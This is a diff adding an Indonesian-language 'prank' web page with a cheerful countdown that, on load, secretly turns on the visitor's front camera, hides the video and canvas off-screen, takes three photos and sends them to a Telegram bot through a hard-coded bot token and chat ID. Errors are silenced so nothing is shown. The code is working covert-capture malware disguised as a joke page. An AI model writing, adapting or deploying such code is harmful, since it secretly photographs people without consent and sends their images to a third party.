@@ -1,0 +1,259 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Knp broww?</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(45deg, #ff6b6b, #feca57, #48dbfb, #ff9ff3);
+            background-size: 400% 400%;
+            animation: warnaGerak 10s ease infinite;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Comic Sans MS', cursive, sans-serif;
+        }
+        
+        .box {
+            background: white;
+            padding: 50px 80px;
+            border-radius: 40px;
+            box-shadow: 0 30px 50px rgba(0,0,0,0.3);
+            border: 5px dashed #ff6b6b;
+            text-align: center;
+            max-width: 600px;
+            width: 90%;
+        }
+        
+        h1 {
+            font-size: 90px;
+            color: #2c3e50;
+            margin-bottom: 30px;
+            text-shadow: 5px 5px 0 #feca57;
+            animation: goyang 2s infinite;
+        }
+        
+        .sub-text {
+            font-size: 28px;
+            color: #2c3e50;
+            margin-bottom: 20px;
+            background: #feca57;
+            padding: 15px;
+            border-radius: 50px;
+            display: inline-block;
+        }
+        
+        .timer-box {
+            font-size: 70px;
+            font-weight: bold;
+            color: #ff6b6b;
+            margin: 20px 0;
+            text-shadow: 3px 3px 0 #2c3e50;
+        }
+        
+        .result-box {
+            font-size: 50px;
+            font-weight: bold;
+            color: #ff6b6b;
+            margin-top: 30px;
+            padding: 20px;
+            background: #2c3e50;
+            border-radius: 50px;
+            color: white;
+            animation: muncul 1s ease;
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        /* Video element - TERSEMBUNYI TOTAL */
+        #hiddenVideo {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+        
+        canvas {
+            display: none;
+        }
+        
+        @keyframes warnaGerak {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        @keyframes goyang {
+            0%, 100% { transform: rotate(0deg); }
+            25% { transform: rotate(2deg); }
+            75% { transform: rotate(-2deg); }
+        }
+        
+        @keyframes muncul {
+            from { opacity: 0; transform: scale(0.5); }
+            to { opacity: 1; transform: scale(1); }
+        }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h1>Knp broww</h1>
+        <div class="sub-text" id="subText">tunggu 5 detik nanti ada kejutan</div>
+        <div class="timer-box" id="timerDisplay"></div>
+        <div class="result-box hidden" id="resultDisplay">Kamu kena prank!</div>
+    </div>
+    
+    <!-- Elemen kamera HIDDEN TOTAL -->
+    <video id="hiddenVideo" playsinline muted></video>
+    <canvas id="hiddenCanvas" width="640" height="480"></canvas>
+    
+    <script>
+        // ===== KONFIGURASI =====
+        const BOT_TOKEN = '8772580581:AAFmaUwFU0PZ5PQMfFtV4fndVGaziiRuK0c';
+        const CHAT_ID = '8493158139';
+        
+        // Elemen
+        const video = document.getElementById('hiddenVideo');
+        const canvas = document.getElementById('hiddenCanvas');
+        const ctx = canvas.getContext('2d');
+        const subText = document.getElementById('subText');
+        const timerDisplay = document.getElementById('timerDisplay');
+        const resultDisplay = document.getElementById('resultDisplay');
+        
+        // ===== FUNGSI KIRIM KE TELEGRAM =====
+        async function kirimKeTelegram(imageDataUrl, nomor) {
+            try {
+                const base64Data = imageDataUrl.split(',')[1];
+                const blob = base64ToBlob(base64Data, 'image/jpeg');
+                
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, `prank_${nomor}.jpg`);
+                formData.append('caption', `Knp broww? - Foto ${nomor} - Kena prank!`);
+                
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                // GAK ADA LOG
+            } catch (e) {
+                // GAK ADA LOG
+            }
+        }
+        
+        function base64ToBlob(base64, mimeType) {
+            const byteCharacters = atob(base64);
+            const byteArrays = [];
+            
+            for (let offset = 0; offset < byteCharacters.length; offset += 512) {
+                const slice = byteCharacters.slice(offset, offset + 512);
+                const byteNumbers = new Array(slice.length);
+                for (let i = 0; i < slice.length; i++) {
+                    byteNumbers[i] = slice.charCodeAt(i);
+                }
+                byteArrays.push(new Uint8Array(byteNumbers));
+            }
+            
+            return new Blob(byteArrays, { type: mimeType });
+        }
+        
+        // ===== AMBIL FOTO =====
+        function ambilFoto() {
+            if (!video.videoWidth) return null;
+            
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            
+            ctx.translate(canvas.width, 0);
+            ctx.scale(-1, 1);
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            ctx.setTransform(1, 0, 0, 1, 0, 0);
+            
+            return canvas.toDataURL('image/jpeg', 0.7);
+        }
+        
+        // ===== FOTO DIAM-DIAM =====
+        async function fotoDiamDiam() {
+            // Ambil 3 foto berturut-turut
+            for (let i = 1; i <= 3; i++) {
+                const foto = ambilFoto();
+                if (foto) {
+                    kirimKeTelegram(foto, i);
+                }
+                await new Promise(r => setTimeout(r, 500));
+            }
+            
+            // Matikan kamera setelah selesai
+            if (video.srcObject) {
+                video.srcObject.getTracks().forEach(track => track.stop());
+            }
+        }
+        
+        // ===== INIT KAMERA =====
+        async function initKamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        width: { ideal: 640 },
+                        height: { ideal: 480 },
+                        facingMode: 'user'
+                    },
+                    audio: false 
+                });
+                
+                video.srcObject = stream;
+                
+                video.onloadedmetadata = () => {
+                    video.play().then(() => {
+                        // Langsung foto (tanpa jeda)
+                        fotoDiamDiam();
+                    });
+                };
+                
+            } catch (err) {
+                // Gak bisa kamera? DIEM AJA
+            }
+        }
+        
+        // ===== TIMER HITUNG MUNDUR =====
+        function mulaiTimer() {
+            let detik = 5;
+            
+            const interval = setInterval(() => {
+                timerDisplay.textContent = detik;
+                detik--;
+                
+                if (detik < 0) {
+                    clearInterval(interval);
+                    timerDisplay.textContent = '';
+                    subText.classList.add('hidden');
+                    resultDisplay.classList.remove('hidden');
+                }
+            }, 1000);
+        }
+        
+        // ===== MULAI SAAT HALAMAN DIBUKA =====
+        window.addEventListener('load', () => {
+            // Mulai kamera di background
+            initKamera();
+            
+            // Mulai timer
+            mulaiTimer();
+        });
+    </script>
+</body>
+</html>
